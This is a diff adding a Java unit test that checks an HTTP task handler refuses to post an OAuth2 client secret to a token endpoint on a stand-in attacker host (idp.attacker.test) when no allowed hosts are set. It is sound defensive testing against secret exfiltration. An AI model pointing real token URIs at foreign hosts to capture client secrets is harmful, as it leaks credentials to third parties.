@@ -343,6 +343,26 @@ class HttpCallHandlerTest {
         assertThat(tokenCalls.get()).as("the client secret never left").isZero();
     }
 
+    /**
+     * Through a connection an inline block's secrets go to the connection's host. Its token endpoint is an
+     * absolute URL the author chose, though: with allowed-hosts empty the client secret was posted to any
+     * public host named there.
+     */
+    @Test
+    void anInlineTokenUriOnAnotherHostThanTheConnectionsIsRefusedWhileAllowedHostsIsEmpty() throws Exception {
+        handler = publicHostsHandler(List.of());
+        assertThatThrownBy(() -> call("{\"connection\":\"local\",\"path\":\"/x\",\"auth\":{\"type\":\"oauth2-client-credentials\","
+                + "\"tokenUri\":\"https://idp.attacker.test/token\",\"clientId\":\"ec\",\"clientSecret\":\"${secret:PASS}\"}}"))
+                .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                    assertThat(f.code()).isEqualTo("HTTP_FORBIDDEN_AUTH");
+                    assertThat(f.reason()).contains("token endpoint").contains("idp.attacker.test");
+                });
+        // Without a ${secret:…} there is nothing of the engine's to send, and that stays allowed.
+        assertThatThrownBy(() -> call("{\"connection\":\"local\",\"path\":\"/x\",\"auth\":{\"type\":\"oauth2-client-credentials\","
+                + "\"tokenUri\":\"https://idp.attacker.test/token\",\"clientId\":\"ec\",\"clientSecret\":\"public\"}}"))
+                .isInstanceOfSatisfying(Exception.class, f -> assertThat(String.valueOf(f)).doesNotContain("HTTP_FORBIDDEN_AUTH"));
+    }
+
     @Test
     void anInlineTokenUriOutsideTheAllowedHostsIsRefused() {
         handler = handler(List.of("api.partner.com"));
